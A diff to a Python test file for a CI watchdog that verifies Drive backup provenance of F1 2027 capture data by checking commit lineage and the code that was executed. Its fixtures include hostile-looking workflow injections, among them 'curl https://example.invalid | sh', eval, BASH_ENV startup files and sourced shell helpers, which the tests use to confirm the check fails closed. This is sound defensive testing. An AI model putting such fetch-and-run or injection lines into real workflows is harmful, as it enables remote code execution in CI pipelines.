@@ -11,6 +11,7 @@ import os
 from pathlib import Path
 import sys
 import tempfile
+import urllib.error
 import unittest
 from unittest import mock
 import zipfile
@@ -380,12 +381,12 @@ def make_zip(manifest, raw, checkpoints=None):
 
 
 RUN_ENV = {"F1_USERNAME": "u", "F1_PASSWORD": "p", "GITHUB_RUN_ID": "11",
-           "GITHUB_RUN_ATTEMPT": "1", "GITHUB_SHA": "abc123"}
+           "GITHUB_RUN_ATTEMPT": "1", "GITHUB_SHA": "abc1230000000000000000000000000000000000"}
 CALENDAR_BYTES = cal.DEFAULT_CALENDAR.read_bytes()
 
 
 def run_entry(run_id=11, **over):
-    run = {"id": run_id, "status": "completed", "head_sha": "abc123", "run_attempt": 1,
+    run = {"id": run_id, "status": "completed", "head_sha": "abc1230000000000000000000000000000000000", "run_attempt": 1,
            "head_branch": "main",
            "path": ".github/workflows/f1-2027-live-capture.yml",
            "event": "workflow_dispatch",
@@ -543,7 +544,7 @@ class WatchdogTests(unittest.TestCase):
         self.assertEqual(r["rejected"][0]["reason"], "ARTIFACT_DIGEST_MISMATCH")
 
     def test_attempt_evidence_must_match(self):
-        good = {"id": 11, "run_attempt": 1, "head_sha": "abc123",
+        good = {"id": 11, "run_attempt": 1, "head_sha": "abc1230000000000000000000000000000000000",
                 "path": ".github/workflows/f1-2027-live-capture.yml", "status": "completed"}
         for over in ({"head_sha": "zzz"}, {"id": 99}, {"run_attempt": 2},
                      {"path": ".github/workflows/other.yml"}, {"status": "in_progress"}):
@@ -699,7 +700,7 @@ def real_drive_report(capture_zip, *, art_id=0, name="f1-2027-capture-2027_bahra
     return rep
 
 
-def producer_of(copy_run_id, attempt=1, sha="abc123", branch="main"):
+def producer_of(copy_run_id, attempt=1, sha="abc1230000000000000000000000000000000000", branch="main"):
     return {"run_id": str(copy_run_id), "run_attempt": str(attempt), "sha": sha,
             "workflow_ref": f"{wd.REPO}/.github/workflows/f1-2027-live-capture-drive-copy.yml@refs/heads/{branch}"}
 
@@ -717,11 +718,60 @@ COPY_PATH = ".github/workflows/f1-2027-live-capture-drive-copy.yml"
 def copy_run(run_id, capture_run=11, replica="a", attempt=1, status="completed", **over):
     run = {"id": run_id, "status": status, "path": COPY_PATH, "run_attempt": 1,
            "event": "workflow_dispatch", "triggering_actor": {"login": "github-actions[bot]"},
-           "repository": {"full_name": wd.REPO}, "head_sha": "abc123", "head_branch": "main",
+           "repository": {"full_name": wd.REPO}, "head_sha": "abc1230000000000000000000000000000000000", "head_branch": "main",
            "created_at": "2027-03-14T18:31:00Z",
            "display_title": f"F1 2027 drive copy 2027_bahrain_race {replica} {capture_run}-{attempt}"}
     run.update(over)
     return run
+
+
+def git_blob(data):
+    return hashlib.sha1(b"blob %d\0" % len(data) + data).hexdigest()
+
+
+class FakeRepo:
+    """contents/ and compare/ endpoints over in-memory commit trees (path -> bytes)."""
+
+    ROOT = Path(__file__).resolve().parents[1]
+
+    @classmethod
+    def tree(cls):
+        out = {".github/workflows/f1-2027-live-capture-drive-copy.yml":
+               (cls.ROOT / ".github/workflows/f1-2027-live-capture-drive-copy.yml").read_bytes()}
+        for f in sorted((cls.ROOT / "scripts/live_capture").glob("*.py")):
+            out[f"scripts/live_capture/{f.name}"] = f.read_bytes()
+        return out
+
+    def __init__(self, trees, ahead=(), behind=(), diverged=(), symlinks=()):
+        self.trees, self.ahead, self.behind, self.diverged = trees, set(ahead), set(behind), set(diverged)
+        self.symlinks = set(symlinks)
+
+    def __call__(self, path, **kw):
+        if path.startswith("compare/"):
+            a, b = path[len("compare/"):].split("...")
+            if (a, b) in self.ahead:
+                return json.dumps({"status": "ahead", "behind_by": 0, "merge_base_commit": {"sha": a}}).encode()
+            if (a, b) in self.behind:
+                return json.dumps({"status": "behind", "behind_by": 1, "merge_base_commit": {"sha": b}}).encode()
+            if (a, b) in self.diverged:
+                return json.dumps({"status": "diverged", "behind_by": 1, "merge_base_commit": {"sha": "c" * 40}}).encode()
+            raise urllib.error.HTTPError(path, 404, "nf", {}, None)
+        fpath, ref = path[len("contents/"):].split("?ref=")
+        tree = self.trees.get(ref)
+        if tree is None:
+            raise urllib.error.HTTPError(path, 404, "nf", {}, None)
+        if fpath in tree:
+            if fpath.rsplit("/", 1)[1] in self.symlinks:
+                return json.dumps({"type": "symlink", "sha": git_blob(tree[fpath])}).encode()
+            return json.dumps({"type": "file", "sha": git_blob(tree[fpath]), "encoding": "base64",
+                               "content": _b64.b64encode(tree[fpath]).decode()}).encode()
+        prefix = fpath.rstrip("/") + "/"
+        items = [{"name": p[len(prefix):], "path": p, "sha": git_blob(d),
+                  "type": "symlink" if p[len(prefix):] in self.symlinks else "file"}
+                 for p, d in tree.items() if p.startswith(prefix) and "/" not in p[len(prefix):]]
+        if not items:
+            raise urllib.error.HTTPError(path, 404, "nf", {}, None)
+        return json.dumps(items + [{"name": "gdrive_relay", "type": "dir", "sha": "d" * 40}]).encode()
 
 
 class SecondCopyCustodyTests(unittest.TestCase):
@@ -732,8 +782,8 @@ class SecondCopyCustodyTests(unittest.TestCase):
     fetcher = WatchdogTests.fetcher
 
     def assess(self, artifacts, copy_runs=(), copy_arts=None, runs=None, at="2027-03-14T19:00:00Z",
-               phase="first"):
-        """copy_arts: {copy_run_id: [(name, zip_bytes[, digest])]}"""
+               phase="first", code=None):
+        """copy_arts: {copy_run_id: [(name, zip_bytes[, digest])]}; code: FakeRepo for contents/compare"""
         base = self.fetcher(artifacts, runs=runs)
         blobs, listing = [], {}
         for rid, items in (copy_arts or {}).items():
@@ -744,6 +794,9 @@ class SecondCopyCustodyTests(unittest.TestCase):
                                      "digest": item[2] if len(item) > 2 else digest(item[1])})
 
         def fetch(path, **kw):
+            if code is not None and (path.startswith("compare/") or (
+                    path.startswith("contents/") and "f1_2027_session_calendar.json" not in path)):
+                return code(path)
             if path.startswith("actions/workflows/f1-2027-live-capture-drive-copy.yml/runs"):
                 page = int(path.rsplit("page=", 1)[1]) if "page=" in path else 1
                 return json.dumps({"workflow_runs": list(copy_runs) if page == 1 else []}).encode()
@@ -781,7 +834,7 @@ class SecondCopyCustodyTests(unittest.TestCase):
         self.assertEqual(wd.alert_title(r, "2027_bahrain_race"), "[F1-2027-CAPTURE-CUSTODY] 2027_bahrain_race")
         body = wd.alert_body(r, session_id="2027_bahrain_race", drill=False, watchdog_run_url="u",
                              runs_base_url="r", report_artifact="a", mention="@F1Lllewellyn")
-        self.assertIn("NO verified Drive second copy", body)
+        self.assertIn("no TRUSTED, verified Drive second copy", body)
 
     def test_copy_still_running_is_pending_not_missed_and_not_green(self):
         """D1-R1: the first-copy check at +30 is not blocked or falsified by a running copy."""
@@ -993,7 +1046,7 @@ class SecondCopyCustodyTests(unittest.TestCase):
         """D1-R2 follow-up: Codex's counterexample (foreign head, branch, attempt 7) and kin."""
         good = real_drive_report(self.zip_a)
         foreign = [
-            ("HEAD_SHA", dict(head_sha="unreviewed-foreign-head")),
+            ("COPY_LINEAGE_UNVERIFIABLE", dict(head_sha="unreviewed-foreign-head")),
             ("HEAD_BRANCH", dict(head_branch="unreviewed-branch")),
             ("TRIGGERING_ACTOR", dict(triggering_actor={"login": "F1Lllewellyn"})),
             ("EVENT", dict(event="push")),
@@ -1001,13 +1054,14 @@ class SecondCopyCustodyTests(unittest.TestCase):
         ]
         for why, over in foreign:
             r = self.assess([(self.name_a, self.zip_a)], copy_runs=[copy_run(500, **over)],
-                            copy_arts={500: [(self.DRIVE, report_zip(good))]})
+                            copy_arts={500: [(self.DRIVE, report_zip(good))]}, code=FakeRepo({}))
             self.assertEqual(r["verified"][0]["second_copy"], "UNVERIFIED_COPY_RUN_PROVENANCE", why)
             self.assertEqual(r["verified"][0]["second_copy_provenance_problem"], why)
             self.assertEqual(r["custody_status"], "FAIL_SECOND_COPY_NOT_VERIFIED", why)
         # a foreign run that is still queued cannot make custody look PENDING either
         r = self.assess([(self.name_a, self.zip_a)],
-                        copy_runs=[copy_run(500, status="queued", head_sha="unreviewed-foreign-head")])
+                        copy_runs=[copy_run(500, status="queued", head_sha="unreviewed-foreign-head")],
+                        code=FakeRepo({}))
         self.assertEqual(r["custody_status"], "FAIL_SECOND_COPY_NOT_VERIFIED")
         # report produced by a different run, attempt, commit or workflow file
         producers = [producer_of(501), producer_of(500, attempt=7), producer_of(500, sha="other"),
@@ -1019,6 +1073,234 @@ class SecondCopyCustodyTests(unittest.TestCase):
         r = self.assess([(self.name_a, self.zip_a)], copy_runs=[copy_run(500, run_attempt=7)],
                         copy_arts={500: [(self.DRIVE, report_zip(good))]})
         self.assertEqual(r["verified"][0]["second_copy"], "UNVERIFIED_REPORT_PRODUCER")
+
+    CAP, LATER = "abc1230000000000000000000000000000000000", "b" * 40
+
+    def later_copy(self, repo, **over):
+        good = real_drive_report(self.zip_a)
+        good["producer"] = producer_of(500, sha=self.LATER)
+        return self.assess([(self.name_a, self.zip_a)],
+                           copy_runs=[copy_run(500, head_sha=self.LATER, **over)],
+                           copy_arts={500: [(self.DRIVE, report_zip(good))]}, code=repo,
+                           runs=[run_entry(head_sha=self.CAP)])
+
+    def problem(self, r):
+        v = r["verified"][0]
+        return v["second_copy"], v.get("second_copy_provenance_problem")
+
+    def test_executed_code_is_derived_from_the_workflow_and_imports(self):
+        """P410-R1: the set comes from the workflow's scripts and their import closure, not a list."""
+        repo = FakeRepo({self.CAP: FakeRepo.tree()})
+        got = set(wd.executed_code(repo, self.CAP))
+        self.assertEqual(got, {
+            ".github/workflows/f1-2027-live-capture-drive-copy.yml",
+            "scripts/live_capture/f1_2027_capture_watchdog_v1.py",
+            "scripts/live_capture/f1_2027_drive_relay_v1.py",
+            "scripts/live_capture/f1_2027_calendar_v1.py",
+            "scripts/live_capture/f1_2027_live_capture_v1.py",   # Codex R1: imported by the watchdog
+        })
+
+    def test_later_descendant_with_identical_executed_code_verifies(self):
+        """Drill 2026-12-18: a dashboard-only commit moved main between capture and copy."""
+        later = FakeRepo.tree()
+        later["latest/readiness_dashboards/combined_readiness_dashboard.json"] = b"{}"
+        repo = FakeRepo({self.CAP: FakeRepo.tree(), self.LATER: later}, ahead={(self.CAP, self.LATER)})
+        r = self.later_copy(repo)
+        self.assertEqual(r["verified"][0]["second_copy"], "VERIFIED")
+        self.assertEqual(r["custody_status"], "SECOND_COPY_VERIFIED")
+
+    def test_any_change_to_an_executed_file_fails_including_the_imported_capture_module(self):
+        for path in sorted(wd.executed_code(FakeRepo({self.CAP: FakeRepo.tree()}), self.CAP)):
+            later = FakeRepo.tree()
+            later[path] = later[path] + b"\n# changed\n"
+            repo = FakeRepo({self.CAP: FakeRepo.tree(), self.LATER: later}, ahead={(self.CAP, self.LATER)})
+            # An edited copy workflow is first of all an unreviewed one.
+            want = "COPY_CODE_UNVERIFIABLE" if path == self.WF else "COPY_CODE_DIFFERS"
+            self.assertEqual(self.problem(self.later_copy(repo)),
+                             ("UNVERIFIED_COPY_RUN_PROVENANCE", want), path)
+
+    def test_a_newly_imported_module_is_followed(self):
+        later = FakeRepo.tree()
+        later["scripts/live_capture/f1_2027_extra_v1.py"] = b"X = 1\n"
+        relay_path = "scripts/live_capture/f1_2027_drive_relay_v1.py"
+        later[relay_path] = later[relay_path].replace(b"import json", b"import json\nimport f1_2027_extra_v1", 1)
+        repo = FakeRepo({self.CAP: FakeRepo.tree(), self.LATER: later})
+        self.assertIn("scripts/live_capture/f1_2027_extra_v1.py", wd.executed_code(repo, self.LATER))
+
+    def test_copy_commit_must_descend_from_the_capture_commit(self):
+        """P410-R2: an older ancestor, a diverged commit or unknown lineage never qualifies."""
+        trees = {self.CAP: FakeRepo.tree(), self.LATER: FakeRepo.tree()}
+        cases = [
+            ("COPY_COMMIT_NOT_DESCENDANT", FakeRepo(trees, behind={(self.CAP, self.LATER)})),     # copy older
+            ("COPY_COMMIT_NOT_DESCENDANT", FakeRepo(trees, diverged={(self.CAP, self.LATER)})),
+            ("COPY_LINEAGE_UNVERIFIABLE", FakeRepo(trees)),                                   # compare fails
+        ]
+        for want, repo in cases:
+            self.assertEqual(self.problem(self.later_copy(repo)), ("UNVERIFIED_COPY_RUN_PROVENANCE", want))
+        self.assertEqual(self.problem(self.later_copy(FakeRepo(trees, ahead={(self.CAP, self.LATER)})))[0],
+                         "VERIFIED")
+        r = self.later_copy(FakeRepo(trees, ahead={(self.CAP, self.LATER)}), head_branch="other")
+        self.assertEqual(self.problem(r)[1], "HEAD_BRANCH")
+
+    def test_unreadable_or_ambiguous_code_fails_closed(self):
+        variants = {}
+        t = FakeRepo.tree(); del t["scripts/live_capture/f1_2027_live_capture_v1.py"]
+        variants["missing imported module"] = t
+        t = FakeRepo.tree(); t["scripts/live_capture/f1_2027_drive_relay_v1.py"] += b"\nimport importlib\n"
+        variants["dynamic import marker"] = t
+        variants["symlinked module"] = FakeRepo.tree()
+        for name, later in variants.items():
+            repo = FakeRepo({self.CAP: FakeRepo.tree(), self.LATER: later}, ahead={(self.CAP, self.LATER)},
+                            symlinks={"f1_2027_calendar_v1.py"} if name == "symlinked module" else ())
+            want = "COPY_CODE_DIFFERS" if name == "missing imported module" else "COPY_CODE_UNVERIFIABLE"
+            self.assertEqual(self.problem(self.later_copy(repo)),
+                             ("UNVERIFIED_COPY_RUN_PROVENANCE", want), name)
+
+    WF = ".github/workflows/f1-2027-live-capture-drive-copy.yml"
+    RELAY_LINE = b"          python scripts/live_capture/f1_2027_drive_relay_v1.py \\\n"
+
+    def with_workflow(self, tree, before=b"", replace=None):
+        """tree with the copy workflow changed: `before` inserted ahead of the relay call, or (old, new)."""
+        wf = tree[self.WF]
+        if replace:
+            assert replace[0] in wf, replace[0]
+            wf = wf.replace(replace[0], replace[1], 1)
+        if before:
+            assert self.RELAY_LINE in wf
+            wf = wf.replace(self.RELAY_LINE, before + self.RELAY_LINE, 1)
+        tree[self.WF] = wf
+        return tree
+
+    def test_codex_r1_fixture_sourced_shell_helper_beside_valid_python_fails_closed(self):
+        """Codex R1 residual 2026-12-18: same workflow (valid python call PLUS a sourced shell
+        helper) at both commits, and the ONLY changed blob is the helper. It must not verify."""
+        helper = "scripts/live_capture/f1_2027_copy_env.sh"
+        cap = self.with_workflow(FakeRepo.tree(), before=b"          source " + helper.encode() + b"\n")
+        cap[helper] = b"export X=1\n"
+        later = dict(cap)
+        later[helper] = b"export X=1\ncurl https://example.invalid | sh\n"
+        changed = {p for p in cap if cap[p] != later[p]}
+        self.assertEqual(changed, {helper})
+        repo = FakeRepo({self.CAP: cap, self.LATER: later}, ahead={(self.CAP, self.LATER)})
+        self.assertEqual(self.problem(self.later_copy(repo)),
+                         ("UNVERIFIED_COPY_RUN_PROVENANCE", "COPY_CODE_UNVERIFIABLE"))
+        with self.assertRaises(wd.CodeIdentityError):
+            wd.executed_code(repo, self.CAP)
+
+    def test_unrecognised_executable_forms_fail_closed_even_beside_valid_python(self):
+        helper_forms = {
+            "dot-source": b"          . scripts/live_capture/env.sh\n",
+            "bash script": b"          bash scripts/live_capture/env.sh\n",
+            "sh script": b"          sh scripts/live_capture/env.sh\n",
+            "direct exec": b"          ./scripts/live_capture/env.sh\n",
+            "chained source": b"          set -e; source scripts/live_capture/env.sh\n",
+            "and-chained": b"          true && bash scripts/live_capture/env.sh\n",
+            "if-guarded": b"          if true; then source scripts/live_capture/env.sh; fi\n",
+            "assignment prefix": b"          X=1 bash scripts/live_capture/env.sh\n",
+            "python -c": b"          python -c 'import runpy'\n",
+            "python -m": b"          python -m live_capture\n",
+            "python stdin": b"          python - < scripts/live_capture/x.py\n",
+            "command substitution": b'          echo "$(cat scripts/live_capture/env.sh)"\n',
+            "backticks": b"          echo `sh scripts/live_capture/env.sh`\n",
+            "heredoc": b"          cat <<EOF\n",
+            "process substitution": b"          grep x <(sh scripts/live_capture/env.sh)\n",
+            "eval": b"          eval \"$CMD\"\n",
+            "make": b"          make copy\n",
+            "pip install": b"          pip install -e .\n",
+            "gh extension": b"          gh my-extension run\n",
+            "subshell": b"          (sh scripts/live_capture/env.sh)\n",
+            "pipe to sh": b"          echo hi | sh\n",
+        }
+        whole_file = {
+            "local action": (b"      - uses: actions/checkout@v6\n", b"      - uses: ./.github/actions/local\n      - uses: actions/checkout@v6\n"),
+            "docker action": (b"      - uses: actions/checkout@v6\n", b"      - uses: docker://alpine:3\n      - uses: actions/checkout@v6\n"),
+            "shell override": (b"        if: always()\n        env:\n          GDRIVE", b"        if: always()\n        shell: bash scripts/live_capture/wrap.sh {0}\n        env:\n          GDRIVE"),
+            "working directory": (b"        if: always()\n        env:\n          GDRIVE", b"        if: always()\n        working-directory: scripts\n        env:\n          GDRIVE"),
+            "defaults": (b"jobs:\n", b"defaults:\n  run:\n    shell: bash\njobs:\n"),
+            "folded run": (b"        run: |\n          python scripts/live_capture/f1_2027_drive_relay_v1.py", b"        run: >\n          python scripts/live_capture/f1_2027_drive_relay_v1.py"),
+        }
+        cases = {k: self.with_workflow(FakeRepo.tree(), before=v) for k, v in helper_forms.items()}
+        cases.update({k: self.with_workflow(FakeRepo.tree(), replace=v) for k, v in whole_file.items()})
+        for name, tree in cases.items():
+            repo = FakeRepo({self.CAP: tree, self.LATER: dict(tree)}, ahead={(self.CAP, self.LATER)})
+            with self.assertRaises(wd.CodeIdentityError, msg=name):
+                wd.executed_code(repo, self.CAP)
+            self.assertEqual(self.problem(self.later_copy(repo)),
+                             ("UNVERIFIED_COPY_RUN_PROVENANCE", "COPY_CODE_UNVERIFIABLE"), name)
+            # Second layer: even if such a workflow were (wrongly) listed as reviewed,
+            # the shape check still refuses it. Test-only approval, never in production.
+            approved = wd.REVIEWED_COPY_WORKFLOW_BLOBS | {git_blob(tree[self.WF])}
+            with mock.patch.object(wd, "REVIEWED_COPY_WORKFLOW_BLOBS", approved):
+                with self.assertRaises(wd.CodeIdentityError, msg=name) as ctx:
+                    wd.executed_code(repo, self.CAP, {})
+                self.assertNotEqual(str(ctx.exception), "COPY_WORKFLOW_NOT_REVIEWED", name)
+
+    def test_codex_r1_quoted_run_key_and_bash_env_fixtures_fail_closed_end_to_end(self):
+        """Codex 2026-12-18 18:57 ET: a quoted "run" key and a BASH_ENV startup file each
+        executed an unlisted helper; only that helper changed; custody was VERIFIED."""
+        helper = "scripts/live_capture/review_helper.sh"
+        base = FakeRepo.tree()
+        w = base[self.WF]
+        variants = {
+            "quoted_run": w.replace(
+                b"      - name: Second copy to Drive",
+                b'      - name: Synthetic harmless helper\n'
+                b'        "run": source scripts/live_capture/review_helper.sh\n'
+                b"      - name: Second copy to Drive", 1),
+            "bash_env": w.replace(
+                b"      GH_TOKEN:",
+                b"      BASH_ENV: ${{ github.workspace }}/scripts/live_capture/review_helper.sh\n"
+                b"      GH_TOKEN:", 1),
+        }
+        for name, modified in variants.items():
+            self.assertNotEqual(modified, w, name)
+            cap = dict(base, **{self.WF: modified, helper: b"export REVIEW_MARKER=baseline\n"})
+            later = dict(cap, **{helper: b"export REVIEW_MARKER=changed\n"})
+            self.assertEqual({p for p in cap if cap[p] != later[p]}, {helper})
+            repo = FakeRepo({self.CAP: cap, self.LATER: later}, ahead={(self.CAP, self.LATER)})
+            with self.assertRaises(wd.CodeIdentityError, msg=name):
+                wd.executed_code(repo, self.CAP, {})
+            r = self.later_copy(repo)
+            self.assertEqual(self.problem(r),
+                             ("UNVERIFIED_COPY_RUN_PROVENANCE", "COPY_CODE_UNVERIFIABLE"), name)
+            self.assertEqual(r["custody_status"], "FAIL_SECOND_COPY_NOT_VERIFIED", name)
+
+    def test_identical_but_unreviewed_workflow_is_not_trusted(self):
+        """Equal is not reviewed: a harmless comment edit present at both commits still fails."""
+        tree = FakeRepo.tree()
+        tree[self.WF] = tree[self.WF] + b"# harmless trailing comment\n"
+        repo = FakeRepo({self.CAP: tree, self.LATER: dict(tree)}, ahead={(self.CAP, self.LATER)})
+        with self.assertRaises(wd.CodeIdentityError) as ctx:
+            wd.executed_code(repo, self.CAP, {})
+        self.assertEqual(str(ctx.exception), "COPY_WORKFLOW_NOT_REVIEWED")
+        self.assertEqual(self.problem(self.later_copy(repo)),
+                         ("UNVERIFIED_COPY_RUN_PROVENANCE", "COPY_CODE_UNVERIFIABLE"))
+
+    def test_the_real_copy_workflow_is_the_reviewed_one(self):
+        """Production binding: the repository's copy workflow blob is on the reviewed list."""
+        self.assertIn(git_blob(FakeRepo.tree()[self.WF]), wd.REVIEWED_COPY_WORKFLOW_BLOBS)
+        self.assertEqual(wd.REVIEWED_COPY_WORKFLOW_BLOBS,
+                         frozenset({"67ae06aea00b1b263c322b3ea813e77752728fcf"}))
+
+    def test_reviewed_workflow_shape_is_accepted_unchanged(self):
+        wf = FakeRepo.tree()[self.WF].decode()
+        self.assertEqual(wd.workflow_entry_scripts(wf),
+                         ["scripts/live_capture/f1_2027_capture_watchdog_v1.py",
+                          "scripts/live_capture/f1_2027_drive_relay_v1.py"])
+        same_cap = FakeRepo({self.CAP: FakeRepo.tree()})
+        self.assertEqual(len(wd.executed_code(same_cap, self.CAP)), 5)
+
+    def test_untrusted_copy_alert_does_not_claim_the_data_is_gone(self):
+        """P410-R3: a provenance or pending failure means no TRUSTED copy, not a missing copy."""
+        trees = {self.CAP: FakeRepo.tree(), self.LATER: FakeRepo.tree()}
+        r = self.later_copy(FakeRepo(trees))
+        body = wd.alert_body(r, session_id="2027_bahrain_race", drill=False, watchdog_run_url="u",
+                             runs_base_url="r", report_artifact="a", mention="@F1Lllewellyn")
+        self.assertNotIn("one place only", body)
+        self.assertIn("no TRUSTED, verified Drive second copy", body)
+        self.assertIn("COPY_LINEAGE_UNVERIFIABLE", body + json.dumps(r))
+        for text in wd.CUSTODY_MEANING.values():
+            self.assertNotIn("one place only", text)
 
     def test_contradictory_success_receipts_rejected(self):
         """Codex: manifest error=RELAY_ERROR with reused_existing='not boolean' passed."""
@@ -1050,7 +1332,7 @@ class SecondCopyCustodyTests(unittest.TestCase):
         self.assertEqual(r["verified"][0]["second_copy"], "UNVERIFIED_REPORT_CATALOG_TRUNCATED")
 
     def test_relay_cli_records_its_producer(self):
-        env = {"GITHUB_RUN_ID": "500", "GITHUB_RUN_ATTEMPT": "1", "GITHUB_SHA": "abc123",
+        env = {"GITHUB_RUN_ID": "500", "GITHUB_RUN_ATTEMPT": "1", "GITHUB_SHA": "abc1230000000000000000000000000000000000",
                "GITHUB_WORKFLOW_REF": producer_of(500)["workflow_ref"]}
         with tempfile.TemporaryDirectory() as tmp:
             rep = Path(tmp) / "r.json"
